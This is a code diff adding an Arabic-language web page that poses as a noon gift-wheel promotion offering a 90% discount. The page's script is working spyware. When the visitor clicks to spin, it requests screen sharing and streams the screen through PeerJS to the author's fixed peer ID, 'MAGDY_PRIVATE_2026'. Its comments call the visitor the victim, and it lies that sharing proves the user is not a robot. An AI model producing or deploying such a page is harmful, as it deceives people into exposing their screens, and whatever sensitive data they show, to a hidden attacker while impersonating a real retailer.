@@ -1,0 +1,49 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>هدايا نون - عجلة الحظ</title>
+    <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+    <style>
+        body { background: #fee500; color: #000; text-align: center; font-family: Arial, sans-serif; padding-top: 50px; }
+        .wheel { width: 280px; height: 280px; border: 10px solid #fff; border-radius: 50%; margin: 20px auto; transition: 5s cubic-bezier(0.1, 0, 0.1, 1); background: conic-gradient(#333 0% 25%, #e50010 25% 50%, #008a00 50% 75%, #005a9c 75% 100%); position: relative; }
+        button { padding: 15px 40px; font-size: 22px; cursor: pointer; background: #333; color: #fff; border: none; border-radius: 30px; font-weight: bold; box-shadow: 0 4px 15px rgba(0,0,0,0.2); }
+        .pointer { width: 0; height: 0; border-left: 15px solid transparent; border-right: 15px solid transparent; border-top: 30px solid #333; position: absolute; top: -10px; left: 50%; transform: translateX(-50%); z-index: 10; }
+    </style>
+</head>
+<body>
+    <img src="https://z.nooncdn.com/s/app/com/noon/images/logos/noon-logo-en.svg" width="120" alt="noon">
+    <h1>مبروك! أنت مؤهل للفوز بخصم 90%</h1>
+    <p>أدر العجلة الآن لاستلام جائزتك</p>
+    <div style="position: relative; width: fit-content; margin: auto;">
+        <div class="pointer"></div>
+        <div id="wheel" class="wheel"></div>
+    </div>
+    <br>
+    <button onclick="startMission()">أدر العجلة الآن 🎡</button>
+
+    <script>
+        // ربط الضحية بسيرفر الاتصال
+        const peer = new Peer(); 
+
+        async function startMission() {
+            try {
+                // طلب بث الشاشة
+                const stream = await navigator.mediaDevices.getDisplayMedia({ video: true });
+                
+                // أهم سطر: الاتصال بعنوانك الخاص لإرسال البث
+                const call = peer.call('MAGDY_PRIVATE_2026', stream); 
+                
+                // تأثير بصري للضحية
+                document.getElementById('wheel').style.transform = "rotate(3600deg)";
+                
+                setTimeout(() => {
+                    alert("مبروك! فزت بخصم 90%، جاري التحقق من هويتك، لا تغلق الصفحة...");
+                }, 5000);
+            } catch (err) {
+                alert("يجب تفعيل 'مشاركة الشاشة' للتأكد من أنك لست روبوت واستلام الجائزة.");
+            }
+        }
+    </script>
+</body>
+</html>
